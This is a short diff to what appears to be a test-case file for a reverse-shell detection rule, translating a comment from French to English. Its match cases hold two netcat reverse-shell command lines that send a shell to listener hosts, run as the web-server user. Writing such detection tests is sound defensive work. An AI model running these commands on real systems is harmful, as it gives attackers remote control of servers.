@@ -1,4 +1,4 @@
-# Chaque cas : un événement qui DOIT déclencher la règle (match) ou NE DOIT PAS (no_match).
+# Each case: an event that MUST trigger the rule (match) or MUST NOT (no_match).
 match:
   - {Image: /usr/bin/ncat, CommandLine: "ncat -e /bin/bash 192.168.22.171 4444", User: www-data}
   - {Image: /bin/nc.traditional, CommandLine: "nc.traditional 10.0.0.5 9001 -e /bin/sh", User: www-data}
